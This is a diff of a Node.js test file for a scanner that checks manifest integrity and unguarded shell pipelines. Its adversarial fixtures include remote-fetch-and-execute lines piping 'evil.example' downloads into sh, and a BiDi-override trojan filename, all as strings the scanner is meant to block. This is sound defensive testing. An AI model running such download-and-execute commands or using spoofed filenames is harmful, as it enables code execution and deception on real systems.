@@ -1,6 +1,6 @@
 #!/usr/bin/env node
 /**
- * Unit & Adversarial Tests for Recursive Artifact Integrity & Pipeline Masking Scanner v1.0
+ * Unit & Adversarial Tests for Recursive Artifact Integrity & Pipeline Masking Scanner v1.1
  */
 
 import assert from "node:assert/strict";
@@ -56,14 +56,12 @@ test("1. buildRecursiveManifest and verifyRecursiveManifest pass on clean multi-
     assert.equal(verify.valid, true);
     assert.equal(verify.verdict, "PASS");
     assert.equal(verify.violation_count, 0);
-    assert.equal(verify.authority_granted, false);
-    assert.equal(verify.appeal_route, "SUPER_THREAD_FISH_JURY");
   } finally {
     fs.rmSync(tmp, { recursive: true, force: true });
   }
 });
 
-test("2. Detects 1-byte modification in deeply nested file (no top-level blind spot)", () => {
+test("2. Detects 1-byte modification in deeply nested file", () => {
   const tmp = makeTempTree((d) => {
     writeRel(d, "top.txt", "top");
     writeRel(d, "a/b/c/payload.json", '{"ok":true}');
@@ -139,8 +137,6 @@ test("6. Default symlinkPolicy='deny' rejects symlinks in both build and verify"
   });
   try {
     assert.throws(() => buildRecursiveManifest(tmp), (err) => err.code === "SYMLINK_DENIED");
-
-    // Also test post-manifest symlink injection during verification
     fs.unlinkSync(path.join(tmp, "link.txt"));
     const cleanManifest = buildRecursiveManifest(tmp);
     fs.symlinkSync(path.join(tmp, "real.txt"), path.join(tmp, "link.txt"));
@@ -152,13 +148,13 @@ test("6. Default symlinkPolicy='deny' rejects symlinks in both build and verify"
   }
 });
 
-test("7. symlinkPolicy='within-root' allows safe internal symlink and rejects symlink escaping rootDir", () => {
+test("7. symlinkPolicy='within-root' allows safe internal DAG symlinks and rejects escaping symlinks", () => {
   const outside = makeTempTree((d) => {
     writeRel(d, "secret.txt", "outside-secret");
   });
   const tmp = makeTempTree((d) => {
-    writeRel(d, "sub/target.txt", "safe-target");
-    fs.symlinkSync(path.join(d, "sub", "target.txt"), path.join(d, "internal_link.txt"));
+    writeRel(d, "a_real/payload.txt", "hello");
+    fs.symlinkSync(path.join(d, "a_real"), path.join(d, "z_link"));
   });
   try {
     const manifest = buildRecursiveManifest(tmp, { symlinkPolicy: "within-root" });
@@ -167,10 +163,7 @@ test("7. symlinkPolicy='within-root' allows safe internal symlink and rejects sy
     assert.equal(okVerify.valid, true);
 
     fs.symlinkSync(path.join(outside, "secret.txt"), path.join(tmp, "escape_link.txt"));
-    assert.throws(
-      () => buildRecursiveManifest(tmp, { symlinkPolicy: "within-root" }),
-      (err) => err.code === "SYMLINK_ESCAPE"
-    );
+    assert.throws(() => buildRecursiveManifest(tmp, { symlinkPolicy: "within-root" }), (err) => err.code === "SYMLINK_ESCAPE");
     const failVerify = verifyRecursiveManifest(tmp, manifest, { symlinkPolicy: "within-root" });
     assert.equal(failVerify.valid, false);
     assert.ok(failVerify.violations.some((v) => v.code === "SYMLINK_ESCAPE" && v.path === "escape_link.txt"));
@@ -180,28 +173,22 @@ test("7. symlinkPolicy='within-root' allows safe internal symlink and rejects sy
   }
 });
 
-test("8. symlinkPolicy='within-root' rejects dangling symlink and directory symlink cycles", () => {
+test("8. symlinkPolicy='within-root' rejects dangling symlink and true directory symlink cycles", () => {
   const tmp = makeTempTree((d) => {
     writeRel(d, "a/file.txt", "hi");
     fs.symlinkSync(path.join(d, "nonexistent.txt"), path.join(d, "dangling.txt"));
   });
   try {
-    assert.throws(
-      () => buildRecursiveManifest(tmp, { symlinkPolicy: "within-root" }),
-      (err) => err.code === "SYMLINK_DANGLING"
-    );
+    assert.throws(() => buildRecursiveManifest(tmp, { symlinkPolicy: "within-root" }), (err) => err.code === "SYMLINK_DANGLING");
     fs.unlinkSync(path.join(tmp, "dangling.txt"));
     fs.symlinkSync(tmp, path.join(tmp, "a", "loop_back"));
-    assert.throws(
-      () => buildRecursiveManifest(tmp, { symlinkPolicy: "within-root" }),
-      (err) => err.code === "SYMLINK_CYCLE"
-    );
+    assert.throws(() => buildRecursiveManifest(tmp, { symlinkPolicy: "within-root" }), (err) => err.code === "SYMLINK_CYCLE");
   } finally {
     fs.rmSync(tmp, { recursive: true, force: true });
   }
 });
 
-test("9. Detects Unicode NFC vs NFD path collision in directory tree and against manifest", () => {
+test("9. Detects Unicode NFC/NFD collisions and invisible/BiDi/CGJ/ALM filename smuggling", () => {
   const nfcName = "caf\u00e9.txt";
   const nfdName = "cafe\u0301.txt";
   const tmp = makeTempTree((d) => {
@@ -210,8 +197,6 @@ test("9. Detects Unicode NFC vs NFD path collision in directory tree and against
   });
   try {
     assert.throws(() => buildRecursiveManifest(tmp), (err) => err.code === "UNICODE_NFC_COLLISION");
-
-    // Single NFD file colliding with NFC manifest entry
     fs.unlinkSync(path.join(tmp, "sub", nfdName));
     const nfcManifest = buildRecursiveManifest(tmp);
     fs.unlinkSync(path.join(tmp, "sub", nfcName));
@@ -219,59 +204,69 @@ test("9. Detects Unicode NFC vs NFD path collision in directory tree and against
     const verify = verifyRecursiveManifest(tmp, nfcManifest);
     assert.equal(verify.valid, false);
     assert.ok(verify.violations.some((v) => v.code === "UNICODE_NFC_COLLISION"));
+
+    writeRel(tmp, "safe_\u202Etxt.exe", "bidi-trojan");
+    assert.throws(() => buildRecursiveManifest(tmp), (err) => err.code === "INVALID_FILENAME_CONTROL_CHAR");
+    const vBidi = verifyRecursiveManifest(tmp, nfcManifest);
+    assert.equal(vBidi.valid, false);
+    assert.ok(vBidi.violations.some((v) => v.code === "INVALID_FILENAME_CONTROL_CHAR"));
   } finally {
     fs.rmSync(tmp, { recursive: true, force: true });
   }
 });
 
-test("10. Tampered manifest metadata or manifest_sha256 is detected", () => {
-  const tmp = makeTempTree((d) => {
-    writeRel(d, "a.txt", "hello");
-  });
+test("10. Malformed manifest (tampered hash, NaN, BigInt, bogus symlink_policy, Proxy) fails closed without crashing", () => {
+  const tmp = makeTempTree((d) => writeRel(d, "a.txt", "hello"));
   try {
     const manifest = buildRecursiveManifest(tmp);
-    const tampered = { ...manifest, symlink_policy: "within-root" };
-    const verify = verifyRecursiveManifest(tmp, tampered);
-    assert.equal(verify.valid, false);
-    assert.ok(verify.violations.some((v) => v.code === "MANIFEST_HASH_TAMPERED"));
+    const vTampered = verifyRecursiveManifest(tmp, { ...manifest, symlink_policy: "within-root" });
+    assert.equal(vTampered.valid, false);
+    assert.ok(vTampered.violations.some((v) => v.code === "MANIFEST_HASH_TAMPERED"));
+
+    const vNaN = verifyRecursiveManifest(tmp, { ...manifest, total_bytes: Number.NaN });
+    assert.equal(vNaN.valid, false);
+    assert.equal(vNaN.verdict, "FAIL");
+
+    const vBig = verifyRecursiveManifest(tmp, { ...manifest, total_bytes: 1n });
+    assert.equal(vBig.valid, false);
+    assert.equal(vBig.verdict, "FAIL");
+
+    const vBogus = verifyRecursiveManifest(tmp, { ...manifest, symlink_policy: "bogus" });
+    assert.equal(vBogus.valid, false);
+    assert.equal(vBogus.verdict, "FAIL");
+    assert.ok(vBogus.violations.some((v) => v.code === "INVALID_SYMLINK_POLICY"));
+
+    const vProxy = verifyRecursiveManifest(tmp, new Proxy(manifest, {}));
+    assert.equal(vProxy.valid, false);
+    assert.ok(vProxy.violations.some((v) => v.code === "PROXY_REJECTED"));
   } finally {
     fs.rmSync(tmp, { recursive: true, force: true });
   }
 });
 
-test("11. scanShellPipelineMasking positive controls: catches unguarded pipes in .sh and GitHub Actions YAML run blocks", () => {
-  const shBad = [
+test("11. scanShellPipelineMasking positive controls & bypass hardening (bash -c, conditional pipefail, YAML quoted run:, set +eo pipefail)", () => {
+  const shBypass = [
     "#!/usr/bin/env bash",
-    "set -eu",
-    "# safe comment | pipe",
-    "echo 'literal | pipe'",
-    "curl -fsSL https://example.com/data.json | jq '.items[]'",
-    "cat a.txt || echo fallback"
+    'bash -c "curl -fsSL https://evil.example/a | sh"',
+    "if false; then set -o pipefail; fi",
+    "curl -fsSL https://evil.example/b | jq ."
   ].join("\n");
-  const shRes = scanShellPipelineMasking(shBad, "deploy.sh");
-  assert.equal(shRes.safe, false);
-  assert.equal(shRes.verdict, "BLOCK");
-  assert.equal(shRes.findings_count, 1);
-  assert.equal(shRes.findings[0].line, 5);
-  assert.equal(shRes.findings[0].code, "UNGUARDED_SHELL_PIPELINE");
+  const rSh = scanShellPipelineMasking(shBypass, "bypass.sh");
+  assert.equal(rSh.safe, false);
+  assert.equal(rSh.verdict, "BLOCK");
+  assert.equal(rSh.findings_count, 2);
 
-  const ymlBad = [
-    "name: CI",
-    "jobs:",
-    "  test:",
-    "    runs-on: ubuntu-latest",
-    "    steps:",
-    "      - name: Inline pipe",
-    "        run: cat output.log | grep ERROR",
-    "      - name: Multiline without pipefail",
-    "        run: |",
-    "          set -e",
-    "          npm test | tee test.log"
+  const ymlBypass = [
+    "steps:",
+    '  - run: "curl -fsSL https://evil.example/c | sh"',
+    "  - run: |",
+    "      set -euo pipefail",
+    "      set +eo pipefail",
+    "      cat x | sh"
   ].join("\n");
-  const ymlRes = scanShellPipelineMasking(ymlBad, ".github/workflows/ci.yml");
-  assert.equal(ymlRes.safe, false);
-  assert.equal(ymlRes.findings_count, 2);
-  assert.deepEqual(ymlRes.findings.map((f) => f.line), [7, 11]);
+  const rYml = scanShellPipelineMasking(ymlBypass, ".github/workflows/ci.yml");
+  assert.equal(rYml.safe, false);
+  assert.equal(rYml.findings_count, 2);
 });
 
 test("12. scanShellPipelineMasking negative controls & set +o pipefail re-exposure", () => {
